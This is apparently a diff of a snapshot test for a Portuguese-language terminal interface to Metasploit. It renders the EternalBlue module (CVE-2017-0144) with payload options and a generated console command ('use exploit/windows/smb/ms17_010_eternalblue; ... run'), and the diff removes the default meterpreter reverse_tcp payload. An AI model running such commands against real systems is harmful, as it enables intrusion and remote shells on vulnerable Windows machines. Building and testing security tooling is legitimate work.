@@ -11,11 +11,11 @@ expression: "render(120, 40, |a| a.use_module(EB))"
 │  2 Busca         4 ││ SMBPass    opcional                              · ││  ▀▀▀████████▀▀▀    Windows · 2017        │
 │  3 Favoritos       ││                                                    ││   ▄▀████████▀▄     CVE-2017-0144         │
 │                    ││ PAYLOAD / RETORNO                                  ││  ▀   ▀████▀   ▀                          │
-│ EXECUÇÃO           ││ PAYLOAD    windows/x64/meterpreter/reverse_tcp   ✓ ││                                          │
+│ EXECUÇÃO           ││ PAYLOAD    opcional                              · ││                                          │
 │▌ 4 Usar            ││ LHOST      obrigatório                           ! ││ Payload  Target  Advanced  Info          │
 │  5 Scripts         ││ LPORT      4444                                  ✓ ││ ━━━━━━━  ──────  ────────  ────          │
 │  6 Jobs            ││                                                    ││                                          │
-│                    ││                                                    ││ ◆ windows/x64/meterpreter/reverse_tcp    │
+│                    ││                                                    ││ ◇ windows/x64/meterpreter/reverse_tcp    │
 │ WORKSPACE          ││                                                    ││ ◇ windows/x64/meterpreter/bind_tcp       │
 │  7 Alvos           ││                                                    ││ ◇ windows/x64/meterpreter/reverse_https  │
 │  8 Sessões         ││                                                    ││ ◇ windows/x64/shell/reverse_tcp          │
@@ -34,8 +34,8 @@ expression: "render(120, 40, |a| a.use_module(EB))"
 │                    │╰─ conjunto comum; a lista exata vem com o motor ────╯│                                          │
 │                    │╭─ Comandos ─────────────────────────────── y copia ─╮│                                          │
 │                    ││ use exploit/windows/smb/ms17_010_eternalblue; set  ││                                          │
-│                    ││ PAYLOAD windows/x64/meterpreter/reverse_tcp; set   ││                                          │
-│                    ││ RPORT 445; set LPORT 4444; run -j                  ││                                          │
+│                    ││ RPORT 445; set LPORT 4444; run                     ││                                          │
+│                    ││                                                    ││                                          │
 │                    ││                                                    ││                                          │
 │                    ││                                                    ││                                          │
 │                    ││                                                    ││                                          │
